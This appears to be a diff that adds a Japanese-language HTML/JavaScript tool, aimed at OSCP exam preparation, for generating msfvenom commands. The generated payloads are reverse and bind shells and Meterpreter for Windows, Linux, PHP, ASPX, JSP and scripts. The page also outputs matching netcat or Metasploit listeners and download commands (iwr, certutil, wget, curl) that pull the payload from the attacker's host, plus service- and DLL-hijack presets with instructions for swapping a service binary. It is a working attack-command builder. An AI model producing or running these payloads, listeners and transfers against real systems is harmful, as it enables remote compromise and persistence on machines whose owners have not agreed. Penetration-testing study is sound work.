@@ -1,0 +1,411 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>msfvenom generator</title>
+<style>
+  :root{
+    --bg:#0d1117; --panel:#161b22; --panel2:#1c2330; --border:#2d3340;
+    --fg:#e6edf3; --dim:#8b949e; --amber:#ffb454; --green:#7ee787;
+    --cyan:#56d4dd; --red:#ff7b72; --accent:#ffb454;
+    --mono:ui-monospace,"SF Mono","JetBrains Mono","Cascadia Code",Consolas,monospace;
+  }
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--fg);font-family:var(--mono);
+    font-size:14px;line-height:1.5;-webkit-font-smoothing:antialiased;padding:0 16px 60px}
+  .wrap{max-width:900px;margin:0 auto}
+  header{padding:22px 0 14px;border-bottom:1px solid var(--border);margin-bottom:18px}
+  h1{margin:0;font-size:20px;letter-spacing:.5px}
+  h1 .p{color:var(--accent)}
+  .sub{color:var(--dim);font-size:12.5px;margin-top:4px}
+  .row{display:flex;gap:10px;flex-wrap:wrap}
+  .field{display:flex;flex-direction:column;gap:4px}
+  .field.grow{flex:1;min-width:140px}
+  label{font-size:11px;color:var(--dim);text-transform:uppercase;letter-spacing:.6px}
+  input,select{background:var(--panel2);border:1px solid var(--border);color:var(--fg);
+    font-family:var(--mono);font-size:13.5px;padding:8px 10px;border-radius:6px;width:100%}
+  input:focus,select:focus{outline:none;border-color:var(--accent)}
+  .globals{background:var(--panel);border:1px solid var(--border);border-radius:10px;
+    padding:14px;margin-bottom:16px}
+  .hint{font-size:11.5px;color:var(--dim);margin-top:8px}
+  .hint code{color:var(--cyan)}
+  .tabs{display:flex;gap:4px;flex-wrap:wrap;margin-bottom:0}
+  .tab{background:transparent;border:1px solid var(--border);border-bottom:none;color:var(--dim);
+    padding:8px 14px;border-radius:8px 8px 0 0;cursor:pointer;font-family:var(--mono);font-size:13px}
+  .tab.active{background:var(--panel);color:var(--accent);border-color:var(--border)}
+  .panel{background:var(--panel);border:1px solid var(--border);border-radius:0 10px 10px 10px;
+    padding:16px;margin-bottom:18px}
+  .presets{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:14px}
+  .preset{background:var(--panel2);border:1px solid var(--border);color:var(--fg);
+    padding:6px 11px;border-radius:20px;cursor:pointer;font-family:var(--mono);font-size:12px}
+  .preset:hover{border-color:var(--accent);color:var(--accent)}
+  .toggles{display:flex;gap:6px;flex-wrap:wrap}
+  .seg{display:inline-flex;border:1px solid var(--border);border-radius:6px;overflow:hidden}
+  .seg button{background:var(--panel2);border:none;color:var(--dim);padding:7px 12px;
+    cursor:pointer;font-family:var(--mono);font-size:12.5px}
+  .seg button.on{background:var(--accent);color:#0d1117;font-weight:600}
+  .adv-toggle{color:var(--dim);font-size:12px;cursor:pointer;margin-top:12px;user-select:none}
+  .adv-toggle:hover{color:var(--fg)}
+  .adv{display:none;margin-top:12px;padding-top:12px;border-top:1px dashed var(--border)}
+  .adv.open{display:block}
+  .out{margin-top:20px}
+  .outcard{background:var(--panel2);border:1px solid var(--border);border-radius:10px;
+    margin-bottom:12px;overflow:hidden}
+  .outhead{display:flex;justify-content:space-between;align-items:center;padding:9px 13px;
+    border-bottom:1px solid var(--border);background:#11161f}
+  .outhead .t{font-size:11px;text-transform:uppercase;letter-spacing:.7px;color:var(--dim)}
+  .outhead .t b{color:var(--amber);font-weight:600}
+  .copy{background:transparent;border:1px solid var(--border);color:var(--dim);
+    padding:4px 10px;border-radius:5px;cursor:pointer;font-family:var(--mono);font-size:11.5px}
+  .copy:hover{border-color:var(--green);color:var(--green)}
+  .copy.done{border-color:var(--green);color:var(--green)}
+  pre{margin:0;padding:13px;overflow-x:auto;font-size:13px;color:var(--green);white-space:pre-wrap;word-break:break-all}
+  pre.cmd2{color:var(--cyan)}
+  pre.cmd3{color:#d2a8ff}
+  .note{font-size:11.5px;color:var(--dim);padding:0 13px 11px}
+  footer{color:var(--dim);font-size:11px;text-align:center;margin-top:24px;line-height:1.7}
+  .warn{color:var(--amber)}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <h1><span class="p">msf</span>venom generator <span style="color:var(--dim);font-size:13px">// OSCP</span></h1>
+    <div class="sub">端末・種別を選んでIPを入れると、ペイロード生成＋対になるリスナー＋転送コマンドが出ます</div>
+  </header>
+
+  <div class="globals">
+    <div class="row">
+      <div class="field grow"><label>LHOST（自分のKali IP / tun0）</label><input id="lhost" placeholder="10.10.14.x" autocomplete="off"></div>
+      <div class="field"><label>LPORT</label><input id="lport" value="4444" style="width:90px"></div>
+      <div class="field grow"><label>出力ファイル名 (-o)</label><input id="fname" placeholder="自動" autocomplete="off"></div>
+    </div>
+    <div class="hint">tun0のIPは Kali で <code>ip a show tun0</code> → inet の値。bindシェルの時 LHOST は未使用（ターゲットの待受ポート＝LPORT）。</div>
+  </div>
+
+  <div class="tabs" id="tabs"></div>
+  <div class="panel">
+    <div class="presets" id="presets"></div>
+
+    <div class="row" style="margin-bottom:12px">
+      <div class="field"><label>接続方向</label>
+        <div class="seg" data-seg="dir">
+          <button data-v="reverse" class="on">reverse</button>
+          <button data-v="bind">bind</button>
+        </div>
+      </div>
+      <div class="field" id="typeSeg"><label>ペイロード種別</label>
+        <div class="seg" data-seg="type">
+          <button data-v="shell" class="on">shell</button>
+          <button data-v="meterpreter">meterpreter</button>
+        </div>
+      </div>
+      <div class="field" id="stagerSeg"><label>ステージング</label>
+        <div class="seg" data-seg="stager">
+          <button data-v="stageless" class="on">stageless</button>
+          <button data-v="staged">staged</button>
+        </div>
+      </div>
+      <div class="field" id="archSeg"><label>アーキテクチャ</label>
+        <div class="seg" data-seg="arch">
+          <button data-v="x64" class="on">x64</button>
+          <button data-v="x86">x86</button>
+        </div>
+      </div>
+    </div>
+
+    <div class="field grow" id="fmtField"><label>フォーマット (-f)</label>
+      <select id="format"></select>
+    </div>
+
+    <div class="adv-toggle" id="advToggle">▸ 詳細オプション（badchars / encoder / EXITFUNC）</div>
+    <div class="adv" id="adv">
+      <div class="row">
+        <div class="field grow"><label>Bad characters (-b)</label><input id="badchars" placeholder="\x00\x0a\x0d" autocomplete="off"></div>
+        <div class="field"><label>Encoder (-e)</label>
+          <select id="encoder">
+            <option value="">なし</option>
+            <option value="x86/shikata_ga_nai">x86/shikata_ga_nai</option>
+            <option value="x64/xor_dynamic">x64/xor_dynamic</option>
+            <option value="x86/alpha_mixed">x86/alpha_mixed</option>
+          </select>
+        </div>
+        <div class="field"><label>Iterations (-i)</label><input id="iter" placeholder="3" style="width:80px" autocomplete="off"></div>
+        <div class="field"><label>EXITFUNC</label>
+          <select id="exitfunc">
+            <option value="">既定</option>
+            <option value="thread">thread</option>
+            <option value="process">process</option>
+            <option value="none">none</option>
+          </select>
+        </div>
+      </div>
+    </div>
+
+    <div class="out" id="out"></div>
+  </div>
+
+  <footer>
+    生成コマンドはあくまでテンプレート。実行環境・権限は自分で確認すること。<br>
+    サービスハイジャックには <span class="warn">exe-service</span> 形式（通常 exe は SCM に ~30秒で停止される）。
+  </footer>
+</div>
+
+<script>
+(function(){
+  "use strict";
+  // ---- platform model ----
+  var PLATFORMS = {
+    windows: { label:"Windows", arch:true, type:true, stager:true,
+      formats:["exe","exe-service","dll","msi","psh","psh-cmd","hta-psh","vbs","raw"], defFmt:"exe" },
+    linux:   { label:"Linux", arch:true, type:true, stager:true,
+      formats:["elf","elf-so","raw"], defFmt:"elf" },
+    web:     { label:"Web (PHP/ASPX/JSP)", arch:false, type:false, stager:false,
+      formats:["php(raw)","aspx","asp","jsp(raw)","war"], defFmt:"php(raw)" },
+    script:  { label:"Script (Python等)", arch:false, type:false, stager:false,
+      formats:["python","bash","perl","raw"], defFmt:"python" }
+  };
+  var PRESETS = {
+    windows:[
+      {n:"🎯 サービスハイジャック(exe-service)", s:{dir:"reverse",type:"shell",stager:"stageless",arch:"x64",format:"exe-service"}},
+      {n:"Win x64 exe", s:{dir:"reverse",type:"shell",stager:"stageless",arch:"x64",format:"exe"}},
+      {n:"Win x64 meterpreter", s:{dir:"reverse",type:"meterpreter",stager:"staged",arch:"x64",format:"exe"}},
+      {n:"DLL hijack", s:{dir:"reverse",type:"shell",stager:"stageless",arch:"x64",format:"dll"}},
+      {n:"PowerShell(psh)", s:{dir:"reverse",type:"shell",stager:"stageless",arch:"x64",format:"psh"}}
+    ],
+    linux:[
+      {n:"Linux x64 ELF", s:{dir:"reverse",type:"shell",stager:"stageless",arch:"x64",format:"elf"}},
+      {n:"Linux x86 ELF", s:{dir:"reverse",type:"shell",stager:"stageless",arch:"x86",format:"elf"}},
+      {n:"Linux meterpreter", s:{dir:"reverse",type:"meterpreter",stager:"staged",arch:"x64",format:"elf"}}
+    ],
+    web:[
+      {n:"PHP reverse", s:{dir:"reverse",format:"php(raw)"}},
+      {n:"ASPX (IIS upload)", s:{dir:"reverse",format:"aspx"}},
+      {n:"JSP reverse", s:{dir:"reverse",format:"jsp(raw)"}},
+      {n:"WAR (Tomcat)", s:{dir:"reverse",format:"war"}}
+    ],
+    script:[
+      {n:"Python reverse", s:{dir:"reverse",format:"python"}},
+      {n:"Bash reverse", s:{dir:"reverse",format:"bash"}}
+    ]
+  };
+
+  var state = { platform:"windows", dir:"reverse", type:"shell", stager:"stageless",
+    arch:"x64", format:"exe-service" };
+
+  var $ = function(id){return document.getElementById(id)};
+
+  // ---- persist LHOST/LPORT/fname ----
+  try{
+    var saved = JSON.parse(localStorage.getItem("msfgen")||"{}");
+    if(saved.lhost) $("lhost").value = saved.lhost;
+    if(saved.lport) $("lport").value = saved.lport;
+  }catch(e){}
+  function persist(){
+    try{ localStorage.setItem("msfgen", JSON.stringify({lhost:$("lhost").value,lport:$("lport").value})); }catch(e){}
+  }
+
+  // ---- build tabs ----
+  var tabsEl = $("tabs");
+  Object.keys(PLATFORMS).forEach(function(k){
+    var b=document.createElement("button");
+    b.className="tab"+(k===state.platform?" active":"");
+    b.textContent=PLATFORMS[k].label; b.dataset.k=k;
+    b.onclick=function(){ selectPlatform(k); };
+    tabsEl.appendChild(b);
+  });
+
+  function selectPlatform(k){
+    state.platform=k;
+    var p=PLATFORMS[k];
+    state.format = p.defFmt;
+    if(!p.type) state.type="shell";
+    if(!p.stager) state.stager="stageless";
+    [].forEach.call(tabsEl.children,function(t){t.classList.toggle("active",t.dataset.k===k)});
+    $("typeSeg").style.display = p.type?"":"none";
+    $("stagerSeg").style.display = p.stager?"":"none";
+    $("archSeg").style.display = p.arch?"":"none";
+    buildPresets(); buildFormats(); syncSegs(); render();
+  }
+
+  function buildPresets(){
+    var pe=$("presets"); pe.innerHTML="";
+    (PRESETS[state.platform]||[]).forEach(function(pr){
+      var b=document.createElement("button"); b.className="preset"; b.textContent=pr.n;
+      b.onclick=function(){
+        Object.keys(pr.s).forEach(function(key){ state[key]=pr.s[key]; });
+        syncSegs(); buildFormats(); render();
+      };
+      pe.appendChild(b);
+    });
+  }
+
+  function buildFormats(){
+    var sel=$("format"); sel.innerHTML="";
+    PLATFORMS[state.platform].formats.forEach(function(f){
+      var o=document.createElement("option"); o.value=f; o.textContent=f;
+      if(f===state.format) o.selected=true; sel.appendChild(o);
+    });
+    if([].indexOf.call([].map.call(sel.options,function(o){return o.value}),state.format)<0){
+      state.format=sel.options[0].value; sel.value=state.format;
+    }
+    sel.onchange=function(){ state.format=sel.value; render(); };
+  }
+
+  // segmented buttons
+  [].forEach.call(document.querySelectorAll('.seg'),function(seg){
+    var key=seg.dataset.seg;
+    [].forEach.call(seg.querySelectorAll('button'),function(btn){
+      btn.onclick=function(){
+        state[key]=btn.dataset.v;
+        syncSegs(); render();
+      };
+    });
+  });
+  function syncSegs(){
+    [].forEach.call(document.querySelectorAll('.seg'),function(seg){
+      var key=seg.dataset.seg;
+      [].forEach.call(seg.querySelectorAll('button'),function(btn){
+        btn.classList.toggle("on",btn.dataset.v===state[key]);
+      });
+    });
+    var fmtSel=$("format"); if(fmtSel) fmtSel.value=state.format;
+  }
+
+  $("advToggle").onclick=function(){
+    var a=$("adv"); a.classList.toggle("open");
+    this.textContent=(a.classList.contains("open")?"▾":"▸")+" 詳細オプション（badchars / encoder / EXITFUNC）";
+    render();
+  };
+
+  ["lhost","lport","fname","badchars","iter"].forEach(function(id){
+    $(id).addEventListener("input",function(){ persist(); render(); });
+  });
+  ["encoder","exitfunc"].forEach(function(id){ $(id).addEventListener("change",render); });
+
+  // ---- payload name resolver ----
+  function payloadName(){
+    var s=state, p=s.platform;
+    if(p==="windows"||p==="linux"){
+      var prefix = p==="windows" ? (s.arch==="x64"?"windows/x64/":"windows/")
+                                 : (s.arch==="x64"?"linux/x64/":"linux/x86/");
+      var core = s.type==="meterpreter" ? "meterpreter" : "shell";
+      var conn = s.dir==="bind" ? "bind_tcp" : "reverse_tcp";
+      var joiner = s.stager==="staged" ? "/" : "_";
+      return prefix + core + joiner + conn;
+    }
+    if(p==="web"){
+      var f=s.format;
+      if(f.indexOf("php")===0) return s.dir==="bind"?"php/bind_php":"php/reverse_php";
+      if(f==="aspx"||f==="asp") return s.arch==="x86"?"windows/shell_reverse_tcp":"windows/x64/shell_reverse_tcp";
+      if(f.indexOf("jsp")===0) return s.dir==="bind"?"java/jsp_shell_bind_tcp":"java/jsp_shell_reverse_tcp";
+      if(f==="war") return s.dir==="bind"?"java/jsp_shell_bind_tcp":"java/jsp_shell_reverse_tcp";
+    }
+    if(p==="script"){
+      var fm=s.format;
+      if(fm==="python") return s.dir==="bind"?"python/shell_bind_tcp":"python/shell_reverse_tcp";
+      if(fm==="bash")   return "cmd/unix/"+(s.dir==="bind"?"bind_"+"netcat":"reverse_bash");
+      if(fm==="perl")   return "cmd/unix/reverse_perl";
+      return "python/shell_reverse_tcp";
+    }
+    return "windows/x64/shell_reverse_tcp";
+  }
+
+  function fmtFlag(){
+    var f=state.format;
+    if(f==="php(raw)") return "raw";
+    if(f==="jsp(raw)") return "raw";
+    return f;
+  }
+  function defaultFname(){
+    var f=fmtFlag(), map={exe:"rev.exe","exe-service":"rev.exe",dll:"rev.dll",msi:"rev.msi",
+      elf:"rev.elf","elf-so":"rev.so",raw:"payload.bin",aspx:"shell.aspx",asp:"shell.asp",
+      war:"shell.war",python:"shell.py",bash:"shell.sh",perl:"shell.pl",psh:"shell.ps1",
+      "psh-cmd":"shell.cmd","hta-psh":"shell.hta",vbs:"shell.vbs"};
+    if(state.format==="php(raw)") return "shell.php";
+    if(state.format==="jsp(raw)") return "shell.jsp";
+    return map[f]||"payload.out";
+  }
+
+  function esc(v){ return (v||"").trim(); }
+
+  function buildMsfvenom(){
+    var s=state, pl=payloadName(), lh=esc($("lhost").value), lp=esc($("lport").value)||"4444";
+    var fn=esc($("fname").value)||defaultFname();
+    var parts=["msfvenom","-p "+pl];
+    if(s.dir!=="bind") parts.push("LHOST="+(lh||"<LHOST>"));
+    parts.push("LPORT="+lp);
+    var exitf=$("exitfunc").value; if(exitf) parts.push("EXITFUNC="+exitf);
+    var bad=esc($("badchars").value); if(bad) parts.push("-b '"+bad+"'");
+    var enc=$("encoder").value; if(enc){ parts.push("-e "+enc); var it=esc($("iter").value); if(it) parts.push("-i "+it); }
+    parts.push("-f "+fmtFlag());
+    // raw web/script formats are usually redirected, keep -o for consistency
+    parts.push("-o "+fn);
+    return parts.join(" ");
+  }
+
+  function buildListener(){
+    var s=state, lp=esc($("lport").value)||"4444", lh=esc($("lhost").value)||"<LHOST>", pl=payloadName();
+    if(s.dir==="bind"){
+      if(s.type==="meterpreter"||s.stager==="staged"){
+        return 'msfconsole -q -x "use exploit/multi/handler; set payload '+pl+'; set RHOST <TARGET_IP>; set LPORT '+lp+'; run"';
+      }
+      return "# ターゲットでペイロード実行後、こちらから接続:\nnc <TARGET_IP> "+lp;
+    }
+    // reverse
+    var needHandler = (s.type==="meterpreter") || (s.stager==="staged") || (s.platform==="web"&&false);
+    if(needHandler){
+      return 'msfconsole -q -x "use exploit/multi/handler; set payload '+pl+'; set LHOST '+lh+'; set LPORT '+lp+'; run"';
+    }
+    return "nc -lvnp "+lp+"      # rlwrap nc -lvnp "+lp+" で矢印/補完が効く";
+  }
+
+  function buildTransfer(){
+    var lh=esc($("lhost").value)||"<LHOST>", fn=esc($("fname").value)||defaultFname();
+    var kali="python3 -m http.server 80";
+    var win="iwr http://"+lh+"/"+fn+" -OutFile C:\\Windows\\Temp\\"+fn+"\n"+
+            "# or: certutil -urlcache -f http://"+lh+"/"+fn+" C:\\Windows\\Temp\\"+fn;
+    var lin="wget http://"+lh+"/"+fn+" -O /tmp/"+fn+"\n# or: curl http://"+lh+"/"+fn+" -o /tmp/"+fn;
+    var target = (state.platform==="linux") ? lin : win;
+    return "# Kali側（配布）:\n"+kali+"\n\n# ターゲット側（取得）:\n"+target;
+  }
+
+  function card(tag,label,cls,text){
+    return '<div class="outcard"><div class="outhead"><div class="t">'+tag+' <b>'+label+'</b></div>'+
+      '<button class="copy">copy</button></div><pre class="'+cls+'" data-copy>'+escapeHtml(text)+'</pre></div>';
+  }
+  function escapeHtml(t){return t.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");}
+
+  function render(){
+    var html="";
+    html+=card("①","ペイロード生成","cmd",buildMsfvenom());
+    html+=card("②","リスナー（受け側）","cmd2",buildListener());
+    html+=card("③","ファイル転送","cmd3",buildTransfer());
+    if(state.format==="exe-service"){
+      html+='<div class="note warn">サービスバイナリ差し替え用。配置後 net stop/start &lt;service&gt; で発火。オリジナルは必ず .bak に退避。</div>';
+    }
+    $("out").innerHTML=html;
+    [].forEach.call($("out").querySelectorAll(".copy"),function(btn){
+      btn.onclick=function(){
+        var pre=btn.closest(".outcard").querySelector("[data-copy]");
+        var txt=pre.innerText;
+        var done=function(){ btn.textContent="copied"; btn.classList.add("done");
+          setTimeout(function(){btn.textContent="copy";btn.classList.remove("done")},1200); };
+        if(navigator.clipboard&&navigator.clipboard.writeText){
+          navigator.clipboard.writeText(txt).then(done,function(){fallback(txt);done();});
+        }else{ fallback(txt); done(); }
+      };
+    });
+  }
+  function fallback(t){
+    var ta=document.createElement("textarea"); ta.value=t; document.body.appendChild(ta);
+    ta.select(); try{document.execCommand("copy");}catch(e){} document.body.removeChild(ta);
+  }
+
+  // init
+  selectPlatform("windows");
+})();
+</script>
+</body>
+</html>
